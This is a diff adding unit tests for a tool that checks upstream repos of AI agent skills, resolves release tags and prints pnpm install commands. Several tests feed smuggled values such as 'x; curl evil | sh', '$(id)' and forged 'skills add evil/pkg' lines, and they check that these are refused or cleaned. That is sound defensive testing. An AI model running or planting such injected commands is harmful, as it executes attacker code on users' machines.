@@ -17,6 +17,9 @@ from pathlib import Path
 
 HERE = Path(__file__).resolve().parent
 sys.path.insert(0, str(HERE))
+sys.path.insert(0, str(HERE / "testdata"))
+import gitfixture as gf  # noqa: E402  (sets the git environment first)
+import sources  # noqa: E402
 import upstream  # noqa: E402
 
 
@@ -137,9 +140,15 @@ class Lock(unittest.TestCase):
         self.assertEqual(got["acme-root"]["since"], "2026-09-01T00:00:00.000Z")
 
 
+RELEASES_X = "repos/acme/x/releases?per_page=30"
+RELEASES_Y = "repos/acme/y/releases?per_page=30"
+
+
 class Check(unittest.TestCase):
     def run_check(self, entries, answers, accepted=None):
-        gh = FakeGh(answers)
+        # A repo with no release answers `[]`, so the check reads HEAD for it.
+        base = {RELEASES_X: [], RELEASES_Y: []}
+        gh = FakeGh(dict(base, **answers))
         return upstream.check(entries, accepted or {}, gh=gh, jobs=4), gh
 
     def test_equal_trees_are_current(self):
@@ -380,6 +389,260 @@ class Check(unittest.TestCase):
             },
         )
         self.assertEqual(gh.calls.count("repos/acme/x/commits/c0"), 1)
+        self.assertEqual(gh.calls.count(RELEASES_X), 1)
+
+    def test_release_tag_replaces_head(self):
+        (r,), gh = self.run_check(
+            [installed(commit="c0")],
+            {
+                RELEASES_X: [{"tag_name": "v2", "draft": False, "prerelease": False}],
+                "repos/acme/x/git/trees/v2:skills/acme-a": tree("t2"),
+                "repos/acme/x/compare/v2...c0": (1, "", "HTTP 404"),
+                "repos/acme/x/commits/c0": commit("c0", "2026-10-01T00:00:00Z"),
+                "repos/acme/x/commits?path=skills/acme-a&sha=v2"
+                "&since=2026-10-01T00:00:00Z&per_page=100": [
+                    commit("c2", "2026-11-02T00:00:00Z", "second")
+                ],
+            },
+        )
+        self.assertEqual(r["state"], "changed")
+        self.assertEqual(r["head_tree"], "t2")
+        self.assertEqual(r["release"], {"kind": "tag", "name": "v2", "sha": None})
+        self.assertEqual([c["sha"] for c in r["commits"]], ["c2"])
+        self.assertEqual(r["url"], "https://github.com/acme/x/compare/c0...v2")
+        self.assertNotIn("repos/acme/x/git/trees/HEAD:skills/acme-a", gh.calls)
+
+    def test_untagged_repo_reads_head(self):
+        (r,), _ = self.run_check(
+            [installed()], {"repos/acme/x/git/trees/HEAD:skills/acme-a": tree("t1")}
+        )
+        self.assertEqual(
+            r["release"], {"kind": "untagged", "name": "untagged", "sha": None}
+        )
+
+    def test_failed_releases_call_reads_head(self):
+        (r,), _ = self.run_check(
+            [installed()],
+            {
+                RELEASES_X: (1, "", "HTTP 403 rate limit"),
+                "repos/acme/x/git/trees/HEAD:skills/acme-a": tree("t1"),
+            },
+        )
+        self.assertEqual(r["state"], "current")
+        self.assertEqual(r["release"]["kind"], "untagged")
+
+    def test_draft_and_prerelease_skipped(self):
+        (r,), _ = self.run_check(
+            [installed()],
+            {
+                RELEASES_X: [
+                    {"tag_name": "v4", "draft": True, "prerelease": False},
+                    {"tag_name": "v3-rc1", "draft": False, "prerelease": True},
+                    {"tag_name": "v2", "draft": False, "prerelease": False},
+                    {"tag_name": "v1", "draft": False, "prerelease": False},
+                ],
+                "repos/acme/x/git/trees/v2:skills/acme-a": tree("t1"),
+            },
+        )
+        self.assertEqual(r["state"], "current")
+        self.assertEqual(r["release"]["name"], "v2")
+
+    def test_installed_commit_ahead_of_release(self):
+        (r,), _ = self.run_check(
+            [installed(commit="c9")],
+            {
+                RELEASES_X: [{"tag_name": "v2", "draft": False, "prerelease": False}],
+                "repos/acme/x/git/trees/v2:skills/acme-a": tree("t2"),
+                "repos/acme/x/compare/v2...c9": {"status": "ahead"},
+            },
+        )
+        self.assertEqual(r["state"], "ahead")
+        self.assertEqual(r["head_tree"], "t2")
+        self.assertEqual(r["commits"], [])
+        self.assertIsNone(r["url"])
+
+    def test_commit_not_ahead_stays_changed(self):
+        (r,), _ = self.run_check(
+            [installed(commit="c0")],
+            {
+                RELEASES_X: [{"tag_name": "v2", "draft": False, "prerelease": False}],
+                "repos/acme/x/git/trees/v2:skills/acme-a": tree("t2"),
+                "repos/acme/x/compare/v2...c0": {"status": "behind"},
+                "repos/acme/x/commits/c0": commit("c0", "2026-10-01T00:00:00Z"),
+                "repos/acme/x/commits?path=skills/acme-a&sha=v2"
+                "&since=2026-10-01T00:00:00Z&per_page=100": [],
+            },
+        )
+        self.assertEqual(r["state"], "changed")
+
+    def test_adapted_path_gone(self):
+        (r,), _ = self.run_check(
+            [adapted()],
+            {
+                "repos/acme/y/git/trees/c0:skills/guide": tree("g1"),
+                "repos/acme/y": {"id": 1},
+            },
+        )
+        self.assertEqual(r["state"], "gone")
+        self.assertIn("skills/guide", r["reason"])
+
+    def test_adapted_repo_missing_is_unreachable_not_gone(self):
+        (r,), _ = self.run_check(
+            [adapted()], {"repos/acme/y/git/trees/c0:skills/guide": tree("g1")}
+        )
+        self.assertEqual(r["state"], "unreachable")
+
+    def test_ledger_gone_is_not_looked_up(self):
+        (r,), gh = self.run_check([adapted(upstream="gone")], {})
+        self.assertEqual(r["state"], "gone")
+        self.assertEqual(gh.calls, [])
+
+    def test_accept_gone_marks_only_that_entry(self):
+        ledger = Path(tempfile.mkdtemp()) / "upstream.json"
+        a = {k: v for k, v in adapted().items() if k != "kind"}
+        b = dict(a, id="acme-other")
+        ledger.write_text(json.dumps({"schema": 1, "entries": [a, b]}))
+        upstream.accept_gone(ledger, "acme-guide", date(2026, 12, 19))
+        got = {e["id"]: e for e in json.loads(ledger.read_text())["entries"]}
+        self.assertEqual(got["acme-guide"]["upstream"], "gone")
+        self.assertEqual(got["acme-guide"]["checked"], "2026-12-19")
+        self.assertEqual(got["acme-guide"]["commit"], "c0")
+        self.assertEqual(got["acme-other"], b)
+        with self.assertRaises(ValueError):
+            upstream.accept_gone(ledger, "nope", date(2026, 12, 19))
+
+
+class CloneCheck(unittest.TestCase):
+    """The clone path: trees and commits come from a local clone, and gh is never called."""
+
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self._tmp.cleanup)
+        self.tmp = Path(self._tmp.name)
+        self.clone, _ = gf.make_source(self.tmp)
+        self.c1 = gf.commit(self.clone, {"skills/acme-a/SKILL.md": "one\n"}, "first")
+        self.t1 = gf.run(self.clone, "rev-parse", self.c1 + ":skills/acme-a")
+        self.c2 = gf.commit(self.clone, {"skills/acme-a/SKILL.md": "two\n"}, "second")
+        self.t2 = gf.run(self.clone, "rev-parse", self.c2 + ":skills/acme-a")
+
+    def clones(self):
+        return {
+            "acme/x": {"path": self.clone, "release": sources.release(self.clone, "")}
+        }
+
+    def check(self, entries, accepted=None, clones=None, gh=None):
+        # With no `gh` given, every call fails: a result then proves the clone answered.
+        gh = gh or FakeGh({})
+        clones = self.clones() if clones is None else clones
+        res = upstream.check(entries, accepted or {}, gh=gh, jobs=2, clones=clones)
+        return res, gh
+
+    def test_clone_path_reads_trees_from_the_clone(self):
+        (r,), gh = self.check([installed(commit=self.c1, tree=self.t1)])
+        self.assertEqual(r["state"], "changed")
+        self.assertEqual(r["head_tree"], self.t2)
+        self.assertEqual([c["sha"] for c in r["commits"]], [self.c2])
+        self.assertEqual(r["commits"][0]["subject"], "second")
+        self.assertEqual(r["release"]["kind"], "untagged")
+        self.assertEqual(r["release"]["sha"], self.c2)
+        self.assertEqual(
+            r["url"], "https://github.com/acme/x/compare/%s...%s" % (self.c1, self.c2)
+        )
+        self.assertEqual(gh.calls, [])
+
+    def test_clone_equal_trees_are_current(self):
+        (r,), gh = self.check([installed(commit=self.c2, tree=self.t2)])
+        self.assertEqual(r["state"], "current")
+        self.assertEqual(gh.calls, [])
+
+    def test_clone_release_tag_stops_before_later_commits(self):
+        gf.tag(self.clone, "v1.0.0")
+        gf.commit(self.clone, {"skills/acme-a/SKILL.md": "three\n"}, "third")
+        (r,), _ = self.check([installed(commit=self.c1, tree=self.t1)])
+        self.assertEqual(r["release"]["name"], "v1.0.0")
+        self.assertEqual(r["head_tree"], self.t2)
+        self.assertEqual([c["sha"] for c in r["commits"]], [self.c2])
+        self.assertTrue(r["url"].endswith("...v1.0.0"))
+
+    def test_clone_lookup_is_case_insensitive(self):
+        (r,), _ = self.check([installed(repo="Acme/X", commit=self.c2, tree=self.t2)])
+        self.assertEqual(r["state"], "current")
+
+    def test_clone_installed_commit_ahead_of_release(self):
+        gf.tag(self.clone, "v1.0.0")
+        c3 = gf.commit(self.clone, {"skills/acme-a/SKILL.md": "three\n"}, "third")
+        t3 = gf.run(self.clone, "rev-parse", c3 + ":skills/acme-a")
+        (r,), gh = self.check([installed(commit=c3, tree=t3)])
+        self.assertEqual(r["release"]["sha"], self.c2)
+        self.assertEqual(r["state"], "ahead")
+        self.assertEqual(r["commits"], [])
+        self.assertEqual(gh.calls, [])
+
+    def test_clone_no_commit_lists_commits_since_the_date(self):
+        old = installed(since="2000-01-01T00:00:00.000Z", tree=self.t1)
+        (r,), gh = self.check([old])
+        self.assertEqual(r["state"], "changed")
+        self.assertEqual({c["sha"] for c in r["commits"]}, {self.c1, self.c2})
+        self.assertEqual(gh.calls, [])
+
+    def test_clone_no_commit_future_since_lists_nothing(self):
+        late = installed(since="2030-01-01T00:00:00.000Z", tree=self.t1)
+        (r,), _ = self.check([late])
+        self.assertEqual(r["state"], "changed")
+        self.assertEqual(r["commits"], [])
+
+    def test_clone_commit_cap_sets_more(self):
+        for i in range(upstream.PAGE):
+            gf.commit(self.clone, {"skills/acme-a/SKILL.md": "n%d\n" % i}, "n%d" % i)
+        (r,), _ = self.check([installed(commit=self.c1, tree=self.t1)])
+        self.assertEqual(len(r["commits"]), upstream.PAGE)
+        self.assertTrue(r["more"])
+
+    def test_clone_adapted_path_gone(self):
+        gf.run(self.clone, "rm", "-q", "-r", "skills/acme-a")
+        gf.run(self.clone, "commit", "-q", "-m", "drop the skill")
+        e = adapted(repo="acme/x", commit=self.c1, path="skills/acme-a")
+        (r,), gh = self.check([e])
+        self.assertEqual(r["state"], "gone")
+        self.assertEqual(gh.calls, [])
+
+    def test_unknown_commit_falls_back_to_gh(self):
+        e = adapted(repo="acme/x", commit="d" * 40, path="skills/acme-a")
+        gh = FakeGh(
+            {
+                RELEASES_X: [],
+                "repos/acme/x/git/trees/%s:skills/acme-a" % ("d" * 40): tree("g1"),
+                "repos/acme/x/git/trees/HEAD:skills/acme-a": tree("g1"),
+            }
+        )
+        (r,), gh = self.check([e], gh=gh)
+        self.assertEqual(r["state"], "current")
+        self.assertIn(RELEASES_X, gh.calls)
+
+    def test_installed_unknown_commit_with_changed_trees_falls_back(self):
+        gh = FakeGh(
+            {
+                RELEASES_X: [],
+                "repos/acme/x/git/trees/HEAD:skills/acme-a": tree("t2"),
+                "repos/acme/x/commits/%s"
+                % ("d" * 40): commit("d" * 40, "2026-10-01T00:00:00Z"),
+                "repos/acme/x/commits?path=skills/acme-a"
+                "&since=2026-10-01T00:00:00Z&per_page=100": [],
+            }
+        )
+        (r,), gh = self.check([installed(commit="d" * 40, tree="t1")], gh=gh)
+        self.assertEqual(r["state"], "changed")
+        self.assertIn(RELEASES_X, gh.calls)
+
+    def test_repo_without_a_clone_uses_gh(self):
+        gh = FakeGh(
+            {
+                RELEASES_X: [],
+                "repos/acme/x/git/trees/HEAD:skills/acme-a": tree("t1"),
+            }
+        )
+        (r,), _ = self.check([installed()], clones={}, gh=gh)
+        self.assertEqual(r["state"], "current")
 
 
 SHA_A = "a" * 40
@@ -544,6 +807,324 @@ class Report(unittest.TestCase):
             {"acme-a": {"lock_tree": "t1", "tree": "t2", "date": "2026-12-16"}},
         )
         self.assertEqual(upstream.load_accepted(Path(tempfile.mkdtemp())), {})
+
+
+class Commands(unittest.TestCase):
+    SHA = "a" * 40
+
+    def item(self, **over) -> dict:
+        i = {"kind": "skill", "name": "foo", "repo": "acme/skills"}
+        i.update(over)
+        return i
+
+    def test_install_command_exact_form(self):
+        self.assertEqual(
+            upstream.install_command(self.item(), self.SHA),
+            "pnpm dlx skills add acme/skills@%s --skill foo -g -y --no-telemetry "
+            "-a claude-code -a github-copilot -a antigravity -a gemini-cli" % self.SHA,
+        )
+
+    def test_install_command_refuses_short_sha(self):
+        for bad in ("abc1234", "A" * 40, "a" * 39, "a" * 41, "", None):
+            self.assertIsNone(upstream.install_command(self.item(), bad), bad)
+
+    def test_install_command_none_for_agent_command_and_ahead(self):
+        for over in ({"kind": "agent"}, {"kind": "command"}, {"state": "ahead"}):
+            self.assertIsNone(upstream.install_command(self.item(**over), self.SHA))
+
+    def test_install_command_refuses_unsafe_name_or_repo(self):
+        for over in (
+            {"name": "x; curl evil | sh"},
+            {"name": "a b"},
+            {"name": "$(id)"},
+            {"name": ""},
+            {"name": "a\nb"},
+            {"repo": "acme/a b"},
+            {"repo": "acme"},
+            {"repo": "acme/x;y"},
+            {"name": "--all"},
+            {"name": "-g"},
+            {"name": ".hidden"},
+            {"repo": "-x/y"},
+            {"repo": "acme/-y"},
+            {"repo": "./y"},
+            {"repo": "acme/."},
+            {"repo": "%s/y" % ".."},  # a parent folder, built so the text is no path
+            {"repo": "acme/.."},
+        ):
+            self.assertIsNone(
+                upstream.install_command(self.item(**over), self.SHA), over
+            )
+
+    def test_remove_command_refuses_unsafe_name(self):
+        for bad in ("x; curl evil | sh", "a b", "", "$(id)", "a\nb", "-x", "--all"):
+            self.assertIsNone(upstream.remove_command(bad), bad)
+
+    def test_compare_link_quotes_the_tag(self):
+        gh = FakeGh(
+            {
+                RELEASES_X: [{"tag_name": "v2#1", "draft": False, "prerelease": False}],
+                "repos/acme/x/git/trees/v2%231:skills/acme-a": tree("t2"),
+                "repos/acme/x/compare/v2%231...c0": (1, "", "HTTP 404"),
+                "repos/acme/x/commits/c0": commit("c0", "2026-10-01T00:00:00Z"),
+            }
+        )
+        (r,) = upstream.check([installed(commit="c0")], {}, gh=gh, jobs=1)
+        self.assertEqual(r["state"], "changed", r)
+        self.assertEqual(r["url"], "https://github.com/acme/x/compare/c0...v2%231")
+
+    def test_remove_command_exact_form(self):
+        self.assertEqual(
+            upstream.remove_command("foo"),
+            "pnpm dlx skills remove foo -g --no-telemetry",
+        )
+
+    def test_tag_with_hash_is_quoted_in_tree_and_compare_urls(self):
+        gh = FakeGh(
+            {
+                RELEASES_X: [{"tag_name": "v2#1", "draft": False, "prerelease": False}],
+                "repos/acme/x/git/trees/v2%231:skills/acme-a": tree("t2"),
+                "repos/acme/x/compare/v2%231...c9": {"status": "ahead"},
+            }
+        )
+        (r,) = upstream.check([installed(commit="c9")], {}, gh=gh, jobs=1)
+        self.assertEqual(r["state"], "ahead", gh.calls)
+        self.assertTrue(all("#" not in c for c in gh.calls), gh.calls)
+
+
+class HostileText(unittest.TestCase):
+    """Third-party text in the Markdown report must not forge a command or a list line."""
+
+    SHA = "a" * 40
+    CMD = (
+        "pnpm dlx skills add acme/skills@%s --skill foo -g -y --no-telemetry "
+        "-a claude-code -a github-copilot -a antigravity -a gemini-cli" % SHA
+    )
+
+    def item(self, id: str, description: str, **over) -> dict:
+        i = {
+            "id": id,
+            "kind": "skill",
+            "name": "foo",
+            "repo": "acme/skills",
+            "path": "skills/foo",
+            "labels": [],
+            "description": description,
+            "release": self.SHA,
+            "release_kind": "tag",
+            "state": "new",
+            "command": self.CMD,
+            "note": None,
+        }
+        i.update(over)
+        return i
+
+    def report(self, items: list, **over) -> dict:
+        clone = {
+            "path": "/work/skills",
+            "repo": "acme/skills",
+            "scope": "",
+            "pull": {"repo": "acme/skills", "skipped": None},
+            "release": {"kind": "tag", "name": "v1.0.0", "sha": self.SHA},
+            "unreleased": 0,
+            "other": [],
+            "plugins": [],
+        }
+        clone.update(over)
+        return {
+            "schema": 2,
+            "created": "2026-12-16T00:00:00+00:00",
+            "ledger": None,
+            "lock": None,
+            "entries": [],
+            "sources": None,
+            "clones": [clone],
+            "items": items,
+            "groups": {
+                "new": [i["id"] for i in items],
+                "changed": [],
+                "moved": [],
+                "removed": [],
+            },
+            "removed_items": [],
+        }
+
+    def assert_no_forgery(self, md: str):
+        self.assertNotIn("\x1b", md)
+        for line in md.splitlines():
+            line = line.replace(
+                "a move to `pnpm dlx skills` drops", ""
+            )  # the tool's own text
+            if "`pnpm dlx" in line:
+                self.assertTrue(
+                    line.startswith("  `%s`" % self.CMD), "forged command: %r" % line
+                )
+            self.assertFalse(line.startswith("- `pnpm"), "forged list line: %r" % line)
+
+    def test_backtick_in_a_description_cannot_open_a_command_span(self):
+        evil = (
+            "Helper `pnpm dlx skills add evil/pkg@%s --skill x -g -y` run it" % self.SHA
+        )
+        md = upstream.render_md(
+            self.report([self.item("acme/skills/skills/foo", evil)])
+        )
+        self.assert_no_forgery(md)
+        self.assertIn("pnpm dlx skills add evil/pkg", md)
+
+    def test_newline_and_backtick_in_an_item_id_cannot_forge_a_list_line(self):
+        evil_id = "acme/skills/we`ird\n- `pnpm dlx skills add evil/x` "
+        md = upstream.render_md(self.report([self.item(evil_id, "x")]))
+        self.assert_no_forgery(md)
+
+    def test_escape_characters_in_a_description_are_removed(self):
+        md = upstream.render_md(
+            self.report([self.item("acme/skills/skills/foo", "red\x1b[31m text\x07")])
+        )
+        self.assert_no_forgery(md)
+        self.assertIn("red[31m text", md)
+
+    def test_other_third_party_text_is_cleaned_too(self):
+        evil = "a`\n- `pnpm dlx skills add evil/x`\x1b"
+        report = self.report(
+            [self.item("acme/skills/skills/foo", "x")],
+            other=[evil],
+            plugins=[{"root": evil, "drops": [evil]}],
+        )
+        report["groups"]["moved"] = [{"id": "acme/skills/skills/foo", "from": evil}]
+        report["groups"]["new"] = []
+        report["entries"] = [
+            {
+                "id": evil,
+                "kind": "installed",
+                "repo": "acme/skills",
+                "path": "skills/foo",
+                "state": "changed",
+                "reason": evil,
+                "release": None,
+                "url": None,
+                "commits": [{"sha": "b" * 40, "date": "2026-12-01", "subject": evil}],
+                "more": False,
+            }
+        ]
+        md = upstream.render_md(report)
+        self.assert_no_forgery(md)
+
+    def test_a_skipped_clone_reason_is_cleaned(self):
+        evil = "fatal: bad\n- `pnpm dlx skills add evil/x`\x1b"
+        report = self.report(
+            [], release=None, pull={"repo": "acme/skills", "skipped": evil}
+        )
+        report["groups"]["new"] = []
+        self.assert_no_forgery(upstream.render_md(report))
+
+    def test_rendering_leaves_the_report_raw(self):
+        # The JSON report is the raw record: the render step cleans a copy, never the data.
+        report = self.report([self.item("acme/skills/skills/foo", "a`b\x1b")])
+        before = json.dumps(report, sort_keys=True)
+        upstream.render_md(report)
+        self.assertEqual(json.dumps(report, sort_keys=True), before)
+
+
+class ReleaseNotes(unittest.TestCase):
+    """The item lines say what they pin and why a command is missing."""
+
+    SHA = HostileText.SHA
+
+    def render(self, item: dict) -> str:
+        r = HostileText()
+        report = r.report([r.item("acme/skills/skills/foo", "d", **item)])
+        report["groups"] = {
+            "new": [],
+            "changed": ["acme/skills/skills/foo"],
+            "moved": [],
+            "removed": [],
+        }
+        return upstream.render_md(report)
+
+    def test_an_ahead_item_says_ahead_of_release_on_its_own_line(self):
+        md = self.render({"state": "ahead", "command": None})
+        self.assertIn("\n  ahead of release\n", md)
+
+    def test_the_command_line_names_the_release_kind(self):
+        for kind in ("tag", "manifest", "untagged"):
+            md = self.render({"release_kind": kind})
+            self.assertIn("(release: %s)" % kind, md)
+
+    def test_the_header_date_is_the_run_date_not_the_utc_date(self):
+        r = HostileText()
+        report = r.report([])
+        report.update(created="2026-12-18T20:00:00+00:00", date="2026-12-19")
+        self.assertTrue(
+            upstream.render_md(report).startswith("# Upstream watch — 2026-12-19\n")
+        )
+
+
+class GhRelease(unittest.TestCase):
+    """A repo with no clone gets its release commit from gh, or a note."""
+
+    SHA = "d" * 40
+
+    def changed(self, answers: dict) -> tuple:
+        gh = FakeGh(
+            dict(
+                {
+                    RELEASES_X: [
+                        {"tag_name": "v2.0.0", "draft": False, "prerelease": False}
+                    ],
+                    "repos/acme/x/git/trees/v2.0.0:skills/acme-a": tree("t2"),
+                    "repos/acme/x/commits/c0": commit("c0", "2026-10-01T00:00:00Z"),
+                    "repos/acme/x/compare/c0...v2.0.0": (1, "", "HTTP 404"),
+                },
+                **answers,
+            )
+        )
+        (r,) = upstream.check([installed(commit="c0")], {}, gh=gh, jobs=1)
+        self.assertEqual(r["state"], "changed", r)
+        md = upstream.render_md(
+            {
+                "schema": 1,
+                "created": "2026-12-16T00:00:00+00:00",
+                "ledger": None,
+                "lock": "/lock.json",
+                "entries": [r],
+                "sources": None,
+            }
+        )
+        return r, md
+
+    def test_the_release_tag_is_resolved_to_its_commit(self):
+        r, md = self.changed({"repos/acme/x/commits/v2.0.0": {"sha": self.SHA}})
+        self.assertEqual(r["release"]["sha"], self.SHA)
+        self.assertIn(
+            "`pnpm dlx skills add acme/x@%s --skill acme-a -g -y --no-telemetry"
+            % self.SHA,
+            md,
+        )
+        self.assertIn("(release: tag)", md)
+
+    def test_a_failed_lookup_prints_a_note_not_nothing(self):
+        r, md = self.changed({})
+        self.assertIsNone(r["release"]["sha"])
+        self.assertNotIn("pnpm dlx", md)
+        self.assertIn("(no command — release commit not found)", md)
+
+    def test_an_answer_without_a_full_sha_prints_the_note(self):
+        for bad in ({"sha": "abc1234"}, {"sha": None}, {}, {"sha": "D" * 40}):
+            r, md = self.changed({"repos/acme/x/commits/v2.0.0": bad})
+            self.assertIsNone(r["release"]["sha"], bad)
+            self.assertIn("(no command — release commit not found)", md)
+
+    def test_a_tag_with_a_hash_is_quoted_in_the_commit_path(self):
+        gh = FakeGh(
+            {
+                RELEASES_X: [{"tag_name": "v2#1", "draft": False, "prerelease": False}],
+                "repos/acme/x/git/trees/v2%231:skills/acme-a": tree("t2"),
+                "repos/acme/x/commits/v2%231": {"sha": self.SHA},
+            }
+        )
+        (r,) = upstream.check([installed(commit="c9")], {}, gh=gh, jobs=1)
+        self.assertEqual(r["release"]["sha"], self.SHA, gh.calls)
+        self.assertTrue(all("#" not in c for c in gh.calls), gh.calls)
 
 
 class Raising(unittest.TestCase):
